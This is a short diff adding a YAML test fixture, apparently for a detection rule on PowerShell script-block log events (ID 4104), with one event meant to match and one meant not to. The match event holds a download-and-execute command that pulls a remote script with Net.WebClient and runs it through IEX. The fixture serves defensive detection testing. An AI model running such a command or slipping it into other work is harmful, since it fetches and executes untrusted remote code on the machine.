@@ -1,0 +1,8 @@
+match:
+- Channel: Microsoft-Windows-PowerShell/Operational
+  EventID: 4104
+  ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.5/a.ps1')
+nomatch:
+- Channel: Microsoft-Windows-PowerShell/Operational
+  EventID: 4104
+  ScriptBlockText: (New-Object Net.WebClient).DownloadFile('http://x/a.zip','a.zip')
